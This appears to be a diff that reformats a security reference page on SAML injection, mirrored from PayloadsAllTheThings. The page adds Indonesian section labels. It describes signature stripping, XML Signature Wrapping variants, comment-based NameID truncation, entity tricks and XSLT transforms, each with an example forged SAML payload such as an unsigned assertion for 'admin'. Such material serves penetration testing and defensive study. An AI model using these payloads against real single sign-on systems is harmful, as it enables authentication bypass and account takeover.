@@ -1,57 +1,61 @@
 # SAML Injection
 
-Source page: https://hexbrainai.com/payloads/SAML%20Injection
+---
 
-## Overview
+> Kategori: **Auth & Access Logic** · Total Bab: **9** · Sumber: https://hexbrainai.com/payloads/SAML%20Injection
+
+---
+
+## 1. Overview
 
 > SAML (Security Assertion Markup Language) is an open standard for exchanging authentication and authorization data between parties, in particular, between an identity provider and a service provider. While SAML is widely used to facilitate single sign-on (SSO) and other federated authentication scenarios, improper implementation or misconfiguration can expose systems to various vulnerabilities.
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/SAML%20Injection/README.md#saml-injection
 
-## Tools
+---
 
-- CompassSecurity/SAMLRaider - SAML2 Burp Extension.
-- d0ge/XSW - XML Signature Wrapping Burp Suite Extensions.
-- ZAP Addon/SAML Support - Allows to detect, show, edit, and fuzz SAML requests.
+## 2. Tools
 
-Sources:
+- [CompassSecurity/SAMLRaider](https://github.com/SAMLRaider/SAMLRaider) - SAML2 Burp Extension.
+- [d0ge/XSW](https://github.com/d0ge/XSW) - XML Signature Wrapping Burp Suite Extensions.
+- [ZAP Addon/SAML Support](https://www.zaproxy.org/docs/desktop/addons/saml-support/) - Allows to detect, show, edit, and fuzz SAML requests.
+
+**Referensi:**
 - https://github.com/SAMLRaider/SAMLRaider
 - https://github.com/d0ge/XSW
 - https://www.zaproxy.org/docs/desktop/addons/saml-support/
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/SAML%20Injection/README.md#tools
 
-## Methodology
+---
 
-A SAML Response should contain the
-<samlp:Response xmlns:samlp="urn:oasis:names:tc:SAML:2.0:protocol"
-.
+## 3. Methodology
 
-Sources:
+A SAML Response should contain the `<samlp:Response xmlns:samlp="urn:oasis:names:tc:SAML:2.0:protocol"`.
+
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/SAML%20Injection/README.md#methodology
 
-## Methodology > Invalid Signature
+---
+
+## 4. Methodology > Invalid Signature
 
 Signatures which are not signed by a real CA are prone to cloning. Ensure the signature is signed by a real CA. If the certificate is self-signed, you may be able to clone the certificate or create your own self-signed certificate to replace it.
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/SAML%20Injection/README.md#invalid-signature
 
-## Methodology > Signature Stripping
+---
+
+## 5. Methodology > Signature Stripping
 
 > [...]accepting unsigned SAML assertions is accepting a username without checking the password - @ilektrojohn
 
 The goal is to forge a well formed SAML Assertion without signing it. For some default configurations if the signature section is omitted from a SAML response, then no signature verification is performed.
 
-Example of SAML assertion where
-NameID=admin
-without signature.
+Example of SAML assertion where `NameID=admin` without signature.
 
-html / xml
-26 lines
-Copy
-
-```
+```html
 <?xml version="1.0" encoding="UTF-8"?>
 <saml2p:Response xmlns:saml2p="urn:oasis:names:tc:SAML:2.0:protocol" Destination="http://localhost:7001/saml2/sp/acs/post" ID="id39453084082248801717742013" IssueInstant="2018-04-22T10:28:53.593Z" Version="2.0">
     <saml2:Issuer xmlns:saml2="urn:oasis:names:tc:SAML:2.0:assertion" Format="urn:oasis:names:tc:SAML:2.0:nameidformat:entity">REDACTED</saml2:Issuer>
@@ -80,33 +84,31 @@ Copy
 </saml2p:Response>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/SAML%20Injection/README.md#signature-stripping
 
-## Methodology > XML Signature Wrapping Attacks
+---
+
+## 6. Methodology > XML Signature Wrapping Attacks
 
 XML Signature Wrapping (XSW) attack, some implementations check for a valid signature and match it to a valid assertion, but do not check for multiple assertions, multiple signatures, or behave differently depending on the order of assertions.
 
-- XSW1 : Applies to SAML Response messages. Add a cloned unsigned copy of the Response after the existing signature.
-- XSW2 : Applies to SAML Response messages. Add a cloned unsigned copy of the Response before the existing signature.
-- XSW3 : Applies to SAML Assertion messages. Add a cloned unsigned copy of the Assertion before the existing Assertion.
-- XSW4 : Applies to SAML Assertion messages. Add a cloned unsigned copy of the Assertion within the existing Assertion.
-- XSW5 : Applies to SAML Assertion messages. Change a value in the signed copy of the Assertion and adds a copy of the original Assertion with the signature removed at the end of the SAML message.
-- XSW6 : Applies to SAML Assertion messages. Change a value in the signed copy of the Assertion and adds a copy of the original Assertion with the signature removed after the original signature.
-- XSW7 : Applies to SAML Assertion messages. Add an “Extensions” block with a cloned unsigned assertion.
-- XSW8 : Applies to SAML Assertion messages. Add an “Object” block containing a copy of the original assertion with the signature removed.
+- **XSW1**: Applies to SAML Response messages. Add a cloned unsigned copy of the Response after the existing signature.
+- **XSW2**: Applies to SAML Response messages. Add a cloned unsigned copy of the Response before the existing signature.
+- **XSW3**: Applies to SAML Assertion messages. Add a cloned unsigned copy of the Assertion before the existing Assertion.
+- **XSW4**: Applies to SAML Assertion messages. Add a cloned unsigned copy of the Assertion within the existing Assertion.
+- **XSW5**: Applies to SAML Assertion messages. Change a value in the signed copy of the Assertion and adds a copy of the original Assertion with the signature removed at the end of the SAML message.
+- **XSW6**: Applies to SAML Assertion messages. Change a value in the signed copy of the Assertion and adds a copy of the original Assertion with the signature removed after the original signature.
+- **XSW7**: Applies to SAML Assertion messages. Add an “Extensions” block with a cloned unsigned assertion.
+- **XSW8**: Applies to SAML Assertion messages. Add an “Object” block containing a copy of the original assertion with the signature removed.
 
 In the following example, these terms are used.
 
-- FA : Forged Assertion
-- LA : Legitimate Assertion
-- LAS : Signature of the Legitimate Assertion
+- **FA**: Forged Assertion
+- **LA**: Legitimate Assertion
+- **LAS**: Signature of the Legitimate Assertion
 
-html / xml
-12 lines
-Copy
-
-```
+```html
 <SAMLResponse>
   <FA ID="evil">
       <Subject>Attacker</Subject>
@@ -121,22 +123,16 @@ Copy
 </SAMLResponse>
 ```
 
-In the Github Enterprise vulnerability, this request would verify and create a sessions for
-Attacker
-instead of
-Legitimate User
-, even if
-FA
-is not signed.
+In the Github Enterprise vulnerability, this request would verify and create a sessions for `Attacker` instead of `Legitimate User`, even if `FA` is not signed.
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/SAML%20Injection/README.md#xml-signature-wrapping-attacks
 
-## Methodology > XML Comment Handling
+---
 
-A threat actor who already has authenticated access into a SSO system can authenticate as another user without that individual’s SSO password. This
-vulnerability
-has multiple CVE in the following libraries and products.
+## 7. Methodology > XML Comment Handling
+
+A threat actor who already has authenticated access into a SSO system can authenticate as another user without that individual’s SSO password. This [vulnerability](https://www.bleepstatic.com/images/news/u/986406/attacks/Vulnerabilities/SAML-flaw.png) has multiple CVE in the following libraries and products.
 
 - OneLogin - python-saml - CVE-2017-11427
 - OneLogin - ruby-saml - CVE-2017-11428
@@ -147,45 +143,32 @@ has multiple CVE in the following libraries and products.
 
 Researchers have noticed that if an attacker inserts a comment inside the username field in such a way that it breaks the username, the attacker might gain access to a legitimate user's account.
 
-html / xml
-5 lines
-Copy
-
-```
+```html
 <SAMLResponse>
     <Issuer>https://idp.com/</Issuer>
     <Assertion ID="_id1234">
         <Subject>
-            <NameID>[email protected]<!--XMLCOMMENT-->.evil.com</NameID>
+            <NameID>user@user.com<!--XMLCOMMENT-->.evil.com</NameID>
 ```
 
-Where
-[email protected]
-is the first part of the username, and
-.evil.com
-is the second.
+Where `user@user.com` is the first part of the username, and `.evil.com` is the second.
 
-Sources:
+**Referensi:**
 - https://www.bleepstatic.com/images/news/u/986406/attacks/Vulnerabilities/SAML-flaw.png
-- https://hexbrainai.com/cdn-cgi/l/email-protection
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/SAML%20Injection/README.md#xml-comment-handling
 
-## Methodology > XML External Entity
+---
 
-An alternative exploitation would use
-XML entities
-to bypass the signature verification, since the content will not change, except during XML parsing.
+## 8. Methodology > XML External Entity
+
+An alternative exploitation would use `XML entities` to bypass the signature verification, since the content will not change, except during XML parsing.
 
 In the following example:
 
-- &s; will resolve to the string "s"
-- &f1; will resolve to the string "f1"
+- `&s;` will resolve to the string `"s"`
+- `&f1;` will resolve to the string `"f1"`
 
-html / xml
-20 lines
-Copy
-
-```
+```html
 <?xml version="1.0" encoding="UTF-8"?>
 <!DOCTYPE Response [
   <!ENTITY s "s">
@@ -210,26 +193,18 @@ Copy
 
 The SAML response is accepted by the service provider. Due to the vulnerability, the service provider application reports "taf" as the value of the "uid" attribute.
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/SAML%20Injection/README.md#xml-external-entity
 
-## Methodology > Extensible Stylesheet Language Transformation
+---
 
-An XSLT can be carried out by using the
-transform
-element.
+## 9. Methodology > Extensible Stylesheet Language Transformation
 
-[image
-: http://sso-attacks.org/images/4/49/XSLT1.jpg
-]
-Picture from
-http://sso-attacks.org/XSLT_Attack
+An XSLT can be carried out by using the `transform` element.
 
-html / xml
-17 lines
-Copy
+[[image : http://sso-attacks.org/images/4/49/XSLT1.jpg ]](http://sso-attacks.org/images/4/49/XSLT1.jpg) Picture from [http://sso-attacks.org/XSLT_Attack](http://sso-attacks.org/XSLT_Attack)
 
-```
+```html
 <ds:Signature xmlns:ds="http://www.w3.org/2000/09/xmldsig#">
   ...
     <ds:Transforms>
@@ -249,7 +224,7 @@ Copy
 </ds:Signature>
 ```
 
-Sources:
+**Referensi:**
 - http://sso-attacks.org/images/4/49/XSLT1.jpg
 - http://sso-attacks.org/XSLT_Attack
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/SAML%20Injection/README.md#extensible-stylesheet-language-transformation
